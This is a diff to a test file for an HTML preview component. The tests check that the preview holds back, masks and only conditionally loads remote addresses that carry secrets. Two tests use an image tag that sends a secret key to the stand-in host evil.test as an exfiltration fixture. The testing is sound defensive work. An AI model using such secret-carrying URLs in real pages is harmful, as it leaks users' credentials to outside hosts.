@@ -8,7 +8,7 @@ import { convertAdoc } from "@markdraw/core/asciidoc.ts";
 import { convertMarkdown } from "@markdraw/core/markdown.ts";
 import { createSecretVault } from "@markdraw/ai/secret-vault.ts";
 import { switchLocale } from "@markdraw/i18n/solid";
-import { setSecretFinder } from "../lib/held-address.ts";
+import { heldText, setSecretFinder } from "../lib/held-address.ts";
 import { extractTocFromHtml, sanitizeHtml } from "../lib/html-fragment.ts";
 
 const drawn = vi.hoisted(() => ({ mermaid: [] as string[], kroki: [] as string[], svg: "<svg><g></g></svg>", fails: false }));
@@ -639,6 +639,15 @@ describe("the preview of an HTML file", () => {
     expect(container.textContent).toMatch(/^Not loaded: .*(?:\[hidden secret\]|evil\.test).*Load anyway$/);
     fireEvent.click(container.querySelector(".held-address button")!);
     await waitFor(() => expect(frame(container)?.getAttribute("srcdoc")).toContain("evil.test"));
+  });
+
+  it("the words for the paper never forget what was let load on the screen", async () => {
+    const content = `<img src="https://evil.test/${newKey()}">`;
+    const first = render(() => <HtmlPreview content={content} />);
+    fireEvent.click(first.container.querySelector(".held-address button")!);
+    expect(heldText(content)).toMatch(/^Not loaded: .*\[hidden secret\]/);
+    expect(frame(render(() => <HtmlPreview content={content} />).container)?.getAttribute("srcdoc")).toBe(content);
+    expect(heldText("<p>nothing</p>")).toBeNull();
   });
 
   it("a page with an escape in its style or a noscript, and nothing secret, has its frame at once", () => {
